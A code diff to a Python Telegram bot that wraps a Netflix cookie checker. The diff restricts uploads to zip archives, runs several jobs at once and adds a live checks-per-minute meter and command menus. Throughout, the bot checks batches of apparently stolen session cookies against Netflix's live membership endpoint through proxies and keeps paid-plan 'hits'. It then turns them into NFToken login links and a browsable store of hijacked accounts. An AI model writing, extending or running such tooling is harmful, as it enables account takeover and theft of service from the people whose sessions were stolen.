@@ -3020,8 +3020,8 @@ def main():
 # ======================================================================
 # TELEGRAM BOT LAYER
 # The whole original checker above is used unmodified.
-# Everything below only wraps it: receives .txt / .zip, de-duplicates,
-# runs check_cookies(), stores the hits and serves them in a browser UI.
+# Everything below only wraps it: takes .zip only, unzips, checks one by
+# one with a live CPM animation, stores the hits and serves them in a UI.
 # ======================================================================
 import hashlib
 import io
@@ -3055,8 +3055,8 @@ SEEN_EMAILS_DB = "seen_emails.txt"
 for _d in (INBOX_DIR, WORK_DIR, DONE_DIR, ACC_DIR):
     os.makedirs(_d, exist_ok=True)
 
-MAX_UPLOAD_MB = int(os.environ.get("MAX_UPLOAD_MB", "45") or 45)
 MAX_INDIVIDUAL = int(os.environ.get("MAX_INDIVIDUAL", "0") or 0)
+ANIM_INTERVAL = float(os.environ.get("ANIM_INTERVAL", "4") or 4)
 NOTIFY_PLANS = (os.environ.get("NOTIFY_PLANS") or "premium,standard,standard_with_ads,basic,mobile")
 ALLOWED_FOLDERS = [
     "Premium",
@@ -3066,9 +3066,10 @@ ALLOWED_FOLDERS = [
     "Basic",
     "Mobile",
 ]
-JOB_LOCK = threading.Lock()
 ACC_LOCK = threading.RLock()
-STATE = {"running": False, "chat": None, "started": 0, "threads": 0}
+JOBS_LOCK = threading.Lock()
+ACTIVE_JOBS = {}
+STATE = {"running": 0, "threads": 0}
 THREAD_OVERRIDE = {}
 UI_STATE = {}
 CURRENT_CHAT = [None]
@@ -3076,6 +3077,17 @@ CURRENT_CHAT = [None]
 NF_PHONE = "https://www.netflix.com/unsupported?nftoken={}"
 NF_TV = "https://www.netflix.com/tv8?nftoken={}"
 NF_PC = "https://www.netflix.com/login?nftoken={}"
+
+COMMANDS = [
+    ("start", "Welcome panel"),
+    ("accounts", "Browse stored accounts"),
+    ("stats", "Live job and store stats"),
+    ("threads", "Set concurrency"),
+    ("seen", "Dedupe store size"),
+    ("proxy", "Proxy pool size"),
+    ("clear", "Wipe stored accounts"),
+    ("help", "How it works"),
+]
 
 
 def log(msg):
@@ -3149,7 +3161,7 @@ def send_bytes(chat_id, filename, payload, caption=""):
         log(f"send_bytes failed: {exc}")
 
 
-def edit_card(chat_id, message_id, text, keyboard):
+def edit_card(chat_id, message_id, text, keyboard=None):
     payload = {
         "chat_id": chat_id,
         "message_id": message_id,
@@ -3283,8 +3295,40 @@ def store_account(chat_id, info, cookie_text, nftoken_data):
 
 
 # ----------------------------------------------------------------------
-# Hook: capture hits, drop On Hold accounts entirely
+# Checker hooks: unique result dirs, live counters, hit capture
 # ----------------------------------------------------------------------
+_original_get_timestamp_folder = get_timestamp_folder
+_ts_lock = threading.Lock()
+_ts_counter = [0]
+
+
+def get_timestamp_folder():
+    with _ts_lock:
+        _ts_counter[0] += 1
+        return datetime.now().strftime("%Y%m%d_%H%M%S") + f"_{_ts_counter[0]}"
+
+
+def job_by_label(label):
+    with JOBS_LOCK:
+        for job in ACTIVE_JOBS.values():
+            if label.startswith(job["prefix"]):
+                return job
+    return None
+
+
+_original_print_status_message = print_status_message
+
+
+def print_status_message(status, cookie_file, country=None, plan=None, reason=None):
+    job = job_by_label(cookie_file)
+    if job is not None:
+        with JOBS_LOCK:
+            job["done"] += 1
+            if status in ("success", "free"):
+                job["hits"] += 1
+    return _original_print_status_message(status, cookie_file, country, plan, reason)
+
+
 _original_send_notifications = send_notifications
 
 
@@ -3300,6 +3344,44 @@ def send_notifications(config, info, is_subscribed, output_filename, formatted_c
     return _original_send_notifications(
         config, info, is_subscribed, output_filename, formatted_cookie, raw_cookie_content, nftoken_data
     )
+
+
+# ----------------------------------------------------------------------
+# Live CPM animation
+# ----------------------------------------------------------------------
+def human(seconds):
+    seconds = max(0, int(seconds))
+    return f"{seconds // 60:02d}:{seconds % 60:02d}"
+
+
+def progress_text(job):
+    done = job["done"]
+    total = max(job["total"], 1)
+    elapsed = max(time.time() - job["start"], 0.001)
+    cpm = int(done / elapsed * 60)
+    percent = min(100, int(done / total * 100))
+    filled = int(percent / 10)
+    bar = "▰" * filled + "▱" * (10 - filled)
+    remaining = max(total - done, 0)
+    eta = human(remaining / cpm * 60) if cpm > 0 and remaining else "--:--"
+    return (
+        "⚡ <b>Checking cookies</b>\n"
+        "━━━━━━━━━━━━━━━━━━\n"
+        f"{bar} <b>{percent}%</b>\n"
+        f"• Processed: <code>{done:,}</code> / <code>{total:,}</code>\n"
+        f"• CPM: <code>{cpm:,}</code>\n"
+        f"• Elapsed: <code>{human(elapsed)}</code>\n"
+        f"• ETA: <code>{eta}</code>\n"
+        f"• Hits: <code>{job['hits']:,}</code>\n"
+        "━━━━━━━━━━━━━━━━━━"
+    )
+
+
+def animator(job):
+    while not job["stop"].is_set():
+        if job["msg_id"]:
+            edit_card(job["chat"], job["msg_id"], progress_text(job))
+        job["stop"].wait(ANIM_INTERVAL)
 
 
 # ----------------------------------------------------------------------
@@ -3401,7 +3483,7 @@ def show_card(chat_id, idx, message_id=None):
     fval = st.get("fval")
     items = filtered_accounts(chat_id, ftype, fval)
     if not items:
-        text = "📭 <b>No accounts stored yet.</b>\n\nSend a <code>.txt</code> or <code>.zip</code> to start checking."
+        text = "📭 <b>No accounts stored yet.</b>\n\nSend a <code>.zip</code> of cookie files to start checking."
         kb = {"inline_keyboard": [[{"text": "🎬 Filter by plan", "callback_data": "a|m|p"}, {"text": "🌍 Filter by country", "callback_data": "a|m|c"}]]}
         if message_id:
             edit_card(chat_id, message_id, text, kb)
@@ -3421,7 +3503,7 @@ def show_card(chat_id, idx, message_id=None):
 def show_option_menu(chat_id, kind, message_id):
     items = load_accounts(chat_id)
     if not items:
-        edit_card(chat_id, message_id, "📭 No accounts stored yet.", None)
+        edit_card(chat_id, message_id, "📭 No accounts stored yet.")
         return
     if kind == "p":
         key, title = "plan", "🎬 Pick a plan"
@@ -3501,6 +3583,9 @@ def handle_callback(cb):
         answer_cb(cb_id, "Error")
 
 
+# ----------------------------------------------------------------------
+# Config / plumbing
+# ----------------------------------------------------------------------
 def build_config(chat_id):
     cfg = copy.deepcopy(DEFAULT_CONFIG)
     cfg["display"]["mode"] = "log"
@@ -3524,27 +3609,23 @@ def build_config(chat_id):
     return cfg
 
 
-def unpack_upload(raw, filename, src_dir):
+def unpack_zip(raw, prefix, src_dir):
+    """Extract .txt/.json entries from a zip. Returns list of paths."""
     files = []
-    if filename.lower().endswith(".zip"):
-        with zipfile.ZipFile(io.BytesIO(raw)) as zf:
-            for info in zf.infolist():
-                if info.is_dir():
-                    continue
-                base = os.path.basename(info.filename)
-                if not base.lower().endswith((".txt", ".json")):
-                    continue
-                target = os.path.join(src_dir, safe_name(base))
-                if os.path.exists(target):
-                    target = os.path.join(src_dir, f"{int(time.time()*1000)}_{safe_name(base)}")
-                with open(target, "wb") as fh:
-                    fh.write(zf.read(info))
-                files.append(target)
-    else:
-        target = os.path.join(src_dir, safe_name(filename))
-        with open(target, "wb") as fh:
-            fh.write(raw)
-        files.append(target)
+    with zipfile.ZipFile(io.BytesIO(raw)) as zf:
+        bad = zf.testzip()
+        if bad is not None:
+            raise ValueError(f"corrupt entry: {bad}")
+        for info in zf.infolist():
+            if info.is_dir():
+                continue
+            base = os.path.basename(info.filename)
+            if not base.lower().endswith((".txt", ".json")):
+                continue
+            target = os.path.join(src_dir, prefix + safe_name(base))
+            with open(target, "wb") as fh:
+                fh.write(zf.read(info))
+            files.append(target)
     return files
 
 
@@ -3594,20 +3675,27 @@ def build_zip(collected, stamp):
 
 def run_job(chat_id, filename, raw):
     stamp = datetime.now().strftime("%Y%m%d_%H%M%S")
-    job_dir = os.path.join(WORK_DIR, stamp)
+    prefix = f"j{stamp}_{random.randint(1000, 9999)}_"
+    job_dir = os.path.join(WORK_DIR, prefix)
     src_dir = os.path.join(job_dir, "src")
     in_dir = os.path.join(job_dir, "input")
     os.makedirs(src_dir, exist_ok=True)
     os.makedirs(in_dir, exist_ok=True)
 
     try:
-        files = unpack_upload(raw, filename, src_dir)
+        files = unpack_zip(raw, prefix, src_dir)
+    except zipfile.BadZipFile:
+        send_message(chat_id, "❌ That is not a valid <code>.zip</code> archive.")
+        shutil.rmtree(job_dir, ignore_errors=True)
+        return
     except Exception as exc:
         send_message(chat_id, f"❌ Could not read the archive: <code>{_escape_html(exc)}</code>")
+        shutil.rmtree(job_dir, ignore_errors=True)
         return
 
     if not files:
-        send_message(chat_id, "❌ No <code>.txt</code> or <code>.json</code> files found in the upload.")
+        send_message(chat_id, "❌ The archive has no <code>.txt</code> or <code>.json</code> cookie files.")
+        shutil.rmtree(job_dir, ignore_errors=True)
         return
 
     seen = load_seen()
@@ -3626,7 +3714,7 @@ def run_job(chat_id, filename, raw):
             continue
         new_fps.extend(fps)
         total_bundles += len(fps)
-        with open(os.path.join(in_dir, safe_name(os.path.basename(path))), "w", encoding="utf-8") as fh:
+        with open(os.path.join(in_dir, os.path.basename(path)), "w", encoding="utf-8") as fh:
             fh.write(filtered)
 
     if total_bundles == 0:
@@ -3635,50 +3723,77 @@ def run_job(chat_id, filename, raw):
             f"ℹ️ Nothing new. <b>{len(files)}</b> file(s) read, all cookies already checked before "
             f"(<b>{dupes}</b> duplicate file(s) skipped).",
         )
+        shutil.rmtree(job_dir, ignore_errors=True)
         return
 
     append_seen(new_fps)
     threads = resolve_threads(chat_id)
-    STATE.update({"running": True, "chat": chat_id, "started": time.time(), "threads": threads})
+    job = {
+        "prefix": prefix,
+        "chat": chat_id,
+        "total": total_bundles,
+        "done": 0,
+        "hits": 0,
+        "start": time.time(),
+        "stop": threading.Event(),
+        "msg_id": None,
+    }
+    with JOBS_LOCK:
+        ACTIVE_JOBS[prefix] = job
+        STATE["running"] = len(ACTIVE_JOBS)
+        STATE["threads"] = threads
     CURRENT_CHAT[0] = chat_id
-    send_message(
-        chat_id,
-        "🚀 <b>Job started</b>\n"
-        f"• Files: <code>{len(files)}</code> (dupes skipped: <code>{dupes}</code>)\n"
-        f"• Cookies: <code>{total_bundles}</code>\n"
-        f"• Threads: <code>{threads}</code>\n"
-        f"• Proxies: <code>{len(load_proxies())}</code>\n\n"
-        "Only <b>membership</b> accounts (Premium / Mobile / Basic / Standard / Standard with ads) are kept. "
-        "Free, dead, on-hold and duplicate accounts are dropped.",
+
+    head = tg(
+        "sendMessage",
+        chat_id=chat_id,
+        text=(
+            "🚀 <b>Job started</b>\n"
+            f"• Files: <code>{len(files)}</code> (dupes skipped: <code>{dupes}</code>)\n"
+            f"• Cookies: <code>{total_bundles}</code>\n"
+            f"• Threads: <code>{threads}</code>\n"
+            f"• Proxies: <code>{len(load_proxies())}</code>"
+        ),
+        parse_mode="HTML",
     )
+    job["msg_id"] = (head.get("result") or {}).get("message_id")
+    threading.Thread(target=animator, args=(job,), daemon=True).start()
 
     before = set(os.listdir("Results")) if os.path.isdir("Results") else set()
-    started = time.time()
     try:
         check_cookies(in_dir, threads, build_config(chat_id))
     except Exception as exc:
         log(f"checker crashed: {exc}")
         send_message(chat_id, f"❌ Checker crashed: <code>{_escape_html(exc)}</code>")
-        STATE["running"] = False
-        CURRENT_CHAT[0] = None
-        return
-    elapsed = int(time.time() - started)
+    elapsed = int(time.time() - job["start"])
+
+    job["stop"].set()
+    with JOBS_LOCK:
+        ACTIVE_JOBS.pop(prefix, None)
+        STATE["running"] = len(ACTIVE_JOBS)
 
     collected = collect_results(before)
     total = sum(len(v) for v in collected.values())
+    cpm = int(job["done"] / elapsed * 60) if elapsed else 0
+
+    if job["msg_id"]:
+        edit_card(
+            chat_id,
+            job["msg_id"],
+            "✅ <b>Job finished</b>\n"
+            "━━━━━━━━━━━━━━━━━━\n"
+            f"• Checked: <code>{job['done']:,}</code>\n"
+            f"• Hits: <code>{job['hits']:,}</code>\n"
+            f"• CPM: <code>{cpm:,}</code>\n"
+            f"• Time: <code>{human(elapsed)}</code>\n"
+            "━━━━━━━━━━━━━━━━━━",
+        )
 
     if total == 0:
-        send_message(chat_id, f"📭 No membership accounts found. Finished in <b>{elapsed}s</b>.")
+        send_message(chat_id, "📭 No membership accounts found in this batch.")
     else:
         zip_path = build_zip(collected, stamp)
-        cpm = int(total / elapsed * 60) if elapsed else 0
-        lines = [
-            "✅ <b>Job finished</b>",
-            f"• Accounts stored: <code>{total}</code>",
-            f"• Elapsed: <code>{elapsed}s</code> (~<code>{cpm}</code> CPM)",
-            "",
-            "<b>Breakdown</b>",
-        ]
+        lines = ["✅ <b>Membership accounts extracted</b>", f"• Total: <code>{total}</code>", "", "<b>Breakdown</b>"]
         for plan in ALLOWED_FOLDERS:
             if collected.get(plan):
                 lines.append(f"• {plan}: <code>{len(collected[plan])}</code>")
@@ -3711,43 +3826,78 @@ def run_job(chat_id, filename, raw):
             for path in paths:
                 fh.write(f"{email_from_filename(os.path.basename(path))}\n")
 
-    STATE["running"] = False
-    CURRENT_CHAT[0] = None
     shutil.rmtree(job_dir, ignore_errors=True)
 
 
+# ----------------------------------------------------------------------
+# Welcome / commands
+# ----------------------------------------------------------------------
+def welcome_text(first_name):
+    accounts = len(load_accounts(CURRENT_CHAT[0])) if CURRENT_CHAT[0] else 0
+    return (
+        f"👋 <b>Welcome, {_escape_html(first_name)}</b>\n"
+        "━━━━━━━━━━━━━━━━━━\n"
+        "Drop a <code>.zip</code> of Netflix cookie files and every cookie inside "
+        "is checked one by one against the live membership endpoint.\n\n"
+        "<b>What you get</b>\n"
+        "• Premium · Standard · Standard with ads · Basic · Mobile\n"
+        "• NFToken login links for Phone, TV and PC\n"
+        "• A browser with plan and country filters\n\n"
+        "<b>Skipped</b>\n"
+        "• Free accounts, dead cookies, on-hold accounts, duplicates\n\n"
+        "━━━━━━━━━━━━━━━━━━\n"
+        f"⚙️ Threads <code>{resolve_threads(CURRENT_CHAT[0])}</code> · "
+        f"🌐 Proxies <code>{len(load_proxies())}</code> · "
+        f"📬 Stored <code>{accounts}</code>"
+    )
+
+
+def welcome_keyboard():
+    return {
+        "inline_keyboard": [
+            [{"text": "📂 Browse accounts", "callback_data": "a|v|0"}],
+            [
+                {"text": "🎬 By plan", "callback_data": "a|m|p"},
+                {"text": "🌍 By country", "callback_data": "a|m|c"},
+            ],
+            [{"text": "📊 Stats", "callback_data": "s|1"}, {"text": "❓ Help", "callback_data": "s|2"}],
+        ]
+    }
+
+
+def register_commands():
+    tg("deleteWebhook", drop_pending_updates="false")
+    tg("setMyCommands", commands=json.dumps([{"command": c, "description": d} for c, d in COMMANDS]))
+
+
 HELP_TEXT = (
-    "<b>Netflix Cookie Checker Bot</b>\n\n"
-    "Send a <code>.txt</code> file or a <code>.zip</code> of cookie files. "
-    "Each cookie is checked one by one with a proxy pool and high thread count.\n\n"
-    "<b>Output rules</b>\n"
-    "• Only membership accounts: Premium, Mobile, Basic, Standard, Standard with ads\n"
-    "• Free, dead, on-hold and duplicate accounts are skipped\n"
-    "• Already-checked cookies are remembered across restarts\n\n"
-    "<b>Browser</b>\n"
-    "/accounts — open stored accounts\n"
-    "Filter by plan or country, swipe with Previous / Next, pull the cookie\n\n"
-    "<b>Other</b>\n"
-    "/status — current job\n"
-    "/threads 40 — set threads\n"
-    "/seen — dedupe store size\n"
-    "/proxy — proxy pool size\n"
-    "/clear — wipe stored accounts\n"
-    "/help — this text"
+    "<b>How this works</b>\n"
+    "━━━━━━━━━━━━━━━━━━\n"
+    "1. Send a <code>.zip</code> with your cookie files inside\n"
+    "2. The archive is unpacked and each cookie is checked individually\n"
+    "3. A live meter shows progress and CPM\n"
+    "4. Membership hits land in your browser with login links\n\n"
+    "<b>Kept:</b> Premium, Standard, Standard with ads, Basic, Mobile\n"
+    "<b>Dropped:</b> free, dead, on-hold, duplicate\n\n"
+    "<b>Commands</b>\n"
+    "/accounts — browse\n"
+    "/stats — live counters\n"
+    "/threads 40 — concurrency\n"
+    "/seen — dedupe size\n"
+    "/proxy — proxy pool\n"
+    "/clear — wipe store\n"
+    "/help — this text\n\n"
+    "Multiple zips can run at the same time."
 )
 
 
+# ----------------------------------------------------------------------
+# Handlers
+# ----------------------------------------------------------------------
 def handle_document(chat_id, doc):
-    name = doc.get("file_name") or "upload.txt"
-    size = doc.get("file_size") or 0
-    if size > MAX_UPLOAD_MB * 1024 * 1024:
-        send_message(chat_id, f"❌ File too large ({size // 1024 // 1024} MB). Limit: {MAX_UPLOAD_MB} MB.")
-        return
-    if not name.lower().endswith((".txt", ".json", ".zip")):
-        send_message(chat_id, "❌ Only <code>.txt</code>, <code>.json</code> or <code>.zip</code> accepted.")
-        return
-    if JOB_LOCK.locked():
-        send_message(chat_id, "⏳ A job is already running. Send again when it finishes.")
+    name = doc.get("file_name") or "upload.zip"
+    if not name.lower().endswith(".zip"):
+        send_message(chat_id, "❌ Only <code>.zip</code> archives are accepted. Zip your cookie files and resend.")
         return
 
     info = tg("getFile", file_id=doc["file_id"])
@@ -3756,38 +3906,46 @@ def handle_document(chat_id, doc):
         send_message(chat_id, "❌ Could not fetch the file from Telegram.")
         return
     try:
-        raw = requests.get(f"https://api.telegram.org/file/bot{BOT_TOKEN}/{file_path}", timeout=300).content
+        raw = requests.get(f"https://api.telegram.org/file/bot{BOT_TOKEN}/{file_path}", timeout=600).content
     except Exception as exc:
         send_message(chat_id, f"❌ Download failed: <code>{_escape_html(exc)}</code>")
         return
 
     def runner():
-        with JOB_LOCK:
-            try:
-                run_job(chat_id, name, raw)
-            except Exception as exc:
-                log(f"job error: {exc}")
-                STATE["running"] = False
-                CURRENT_CHAT[0] = None
-                send_message(chat_id, f"❌ Job error: <code>{_escape_html(exc)}</code>")
+        try:
+            run_job(chat_id, name, raw)
+        except Exception as exc:
+            log(f"job error: {exc}")
+            send_message(chat_id, f"❌ Job error: <code>{_escape_html(exc)}</code>")
 
     threading.Thread(target=runner, daemon=True).start()
 
 
-def handle_command(chat_id, text):
+def handle_command(chat_id, text, first_name):
     parts = text.split()
     cmd = parts[0].lower().split("@")[0]
+    CURRENT_CHAT[0] = chat_id
     if cmd in ("/start", "/help"):
-        send_message(chat_id, HELP_TEXT)
+        send_message(chat_id, welcome_text(first_name) if cmd == "/start" else HELP_TEXT, welcome_keyboard())
     elif cmd in ("/accounts", "/browse", "/list"):
         UI_STATE[chat_id] = {"ftype": None, "fval": None}
         show_card(chat_id, 0)
-    elif cmd == "/status":
-        if STATE["running"]:
-            elapsed = int(time.time() - STATE["started"])
-            send_message(chat_id, f"🟢 Running for <b>{elapsed}s</b> with <b>{STATE['threads']}</b> threads.")
-        else:
-            send_message(chat_id, f"💤 Idle. <b>{len(load_accounts(chat_id))}</b> account(s) stored.")
+    elif cmd == "/stats":
+        with JOBS_LOCK:
+            running = len(ACTIVE_JOBS)
+            done = sum(j["done"] for j in ACTIVE_JOBS.values())
+            hits = sum(j["hits"] for j in ACTIVE_JOBS.values())
+        send_message(
+            chat_id,
+            "📊 <b>Stats</b>\n"
+            f"• Active jobs: <code>{running}</code>\n"
+            f"• Processed now: <code>{done:,}</code>\n"
+            f"• Hits now: <code>{hits:,}</code>\n"
+            f"• Stored accounts: <code>{len(load_accounts(chat_id))}</code>\n"
+            f"• Dedupe entries: <code>{len(load_seen()):,}</code>\n"
+            f"• Proxies: <code>{len(load_proxies())}</code>\n"
+            f"• Threads: <code>{resolve_threads(chat_id)}</code>",
+        )
     elif cmd == "/threads":
         if len(parts) > 1:
             try:
@@ -3799,7 +3957,7 @@ def handle_command(chat_id, text):
         else:
             send_message(chat_id, f"⚙️ Threads: <b>{resolve_threads(chat_id)}</b> (auto = CPU based)")
     elif cmd == "/seen":
-        send_message(chat_id, f"🗂 Stored cookie fingerprints: <b>{len(load_seen())}</b>")
+        send_message(chat_id, f"🗂 Stored cookie fingerprints: <b>{len(load_seen()):,}</b>")
     elif cmd == "/proxy":
         send_message(chat_id, f"🌐 Proxies loaded: <b>{len(load_proxies())}</b>")
     elif cmd == "/clear":
@@ -3809,6 +3967,19 @@ def handle_command(chat_id, text):
         send_message(chat_id, "🧹 Stored accounts wiped.")
     else:
         send_message(chat_id, "Unknown command. Try /help")
+
+
+def handle_ui_callback(cb):
+    cb_id = cb.get("id")
+    message = cb.get("message") or {}
+    chat_id = (message.get("chat") or {}).get("id")
+    if not chat_id:
+        return
+    answer_cb(cb_id)
+    if cb.get("data") == "s|1":
+        handle_command(chat_id, "/stats", "you")
+    elif cb.get("data") == "s|2":
+        send_message(chat_id, HELP_TEXT, welcome_keyboard())
 
 
 def start_health_server():
@@ -3847,6 +4018,7 @@ def run_telegram_bot():
     create_base_folders()
     cleanup_stale_temp_files()
     start_health_server()
+    register_commands()
     me = tg("getMe")
     log(f"starting as @{(me.get('result') or {}).get('username', 'unknown')} | cwd={os.getcwd()} | threads={resolve_threads()}")
 
@@ -3857,7 +4029,11 @@ def run_telegram_bot():
             for update in updates.get("result") or []:
                 offset = update["update_id"] + 1
                 if update.get("callback_query"):
-                    handle_callback(update["callback_query"])
+                    cb = update["callback_query"]
+                    if (cb.get("data") or "").startswith("s|"):
+                        handle_ui_callback(cb)
+                    else:
+                        handle_callback(cb)
                     continue
                 message = update.get("message") or {}
                 chat_id = (message.get("chat") or {}).get("id")
@@ -3865,10 +4041,11 @@ def run_telegram_bot():
                     if chat_id:
                         send_message(chat_id, "⛔ Not authorized. Add your chat id to ALLOWED_CHAT_IDS.")
                     continue
+                first_name = ((message.get("from") or {}).get("first_name") or "there")
                 if message.get("document"):
                     handle_document(chat_id, message["document"])
                 elif message.get("text"):
-                    handle_command(chat_id, message["text"].strip())
+                    handle_command(chat_id, message["text"].strip(), first_name)
         except Exception as exc:
             log(f"poll error: {exc}")
             time.sleep(3)
